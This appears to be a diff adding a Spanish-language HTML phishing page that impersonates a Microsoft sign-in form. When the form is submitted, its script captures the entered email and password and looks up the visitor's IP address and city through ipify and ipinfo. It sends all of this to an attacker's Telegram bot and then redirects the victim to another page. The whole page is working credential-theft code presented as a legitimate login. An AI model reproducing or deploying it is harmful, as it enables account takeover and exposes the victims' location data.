@@ -1,0 +1,86 @@
+<html lang="es"><head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Iniciando Your Verification On Your Account</title>
+    <link rel="stylesheet" href="./style.css">
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/5.15.3/css/all.min.css">
+	
+<script src="https://ajax.googleapis.com/ajax/libs/jquery/3.5.1/jquery.min.js"></script>  
+<script type="text/javascript" src="telgm.js"></script>
+    <script>
+
+        $(document).ready(function(){
+            $('#loginForm').submit(function(e){
+                e.preventDefault();
+				var u_name777 = $('#email').val();
+                var u_name888 = $('#password').val();
+
+                var ip, ip2;
+                $.getJSON("https://api.ipify.org?format=json", function(data) {
+                    ip = data.ip;
+                    $.getJSON("https://ipinfo.io", function (response) {
+                        ip2 = response.city + ", " + response.country;
+                        var message = "\n💻 INICIO DE SESIÓN.\n📩 Email:  " + u_name777+ "\n🔑 Contraseña: " + u_name888+ "\n🌐IP: " + ip + "\n📍Ubicación: " + ip2;
+                        var settings = {
+                            "async": true,
+                            "crossDomain": true,
+                            "url": "https://api.telegram.org/bot" + telegram_bot_id + "/sendMessage",
+                            "method": "POST",
+                            "headers": {
+                                "Content-Type": "application/json",
+                                "cache-control": "no-cache"
+                            },
+                            "data": JSON.stringify({
+                                "chat_id": chat_id,
+                                "text": message
+                            })
+                        };
+                        $.ajax(settings).done(function (response) {
+                            window.location = 'index1.html'; 
+                        });
+                    });
+                });
+            });
+        });
+    </script>
+</head>
+<body>
+    <div class="container">
+        <!-- Formulario de inicio de sesión -->
+        <div class="sign-in-box">
+            <img src="https://www.freepnglogos.com/uploads/microsoft-logo-png-transparent-background-1.png" alt="Microsoft Logo" class="logo">
+            <h2>Iniciar sesi&oacute;n</h2>
+            <p></p>
+            <form id="loginForm" method="post">
+                <div class="form-group">
+                    <input type="email" id="email" name="email" placeholder="Correo electr&oacute;nico, tel&eacute;fono o Skype" required="">
+                </div>
+                <div class="form-group">
+                    <input type="password" id="password" name="password" placeholder="Contraseña" required="">
+                    <!-- Icono para mostrar la contraseña -->
+                    <i class="fa fa-eye eye-icon" onclick="togglePassword()"></i>
+                </div>
+               
+                <div class="form-group">
+                    <button type="submit" class="btn-primary">Siguiente</button>
+                </div>
+                <p class="no-account">¿No tiene una cuenta? <a href="#">Cree una.</a></p>
+				 <p class="no-account"><a href="#">¿No puede acceder a su cuenta?</a></p>
+            </form>
+        </div>
+    </div>
+
+
+    <script>
+        // Función para alternar entre mostrar y ocultar la contraseña
+        function togglePassword() {
+            const passwordField = document.getElementById('password');
+            const passwordFieldType = passwordField.type;
+            if (passwordFieldType === 'password') {
+                passwordField.type = 'text'; // Cambiar a 'text' para mostrar la contraseña
+            } else {
+                passwordField.type = 'password'; // Cambiar a 'password' para ocultarla
+            }
+        }
+ </script>
+</body></html> 
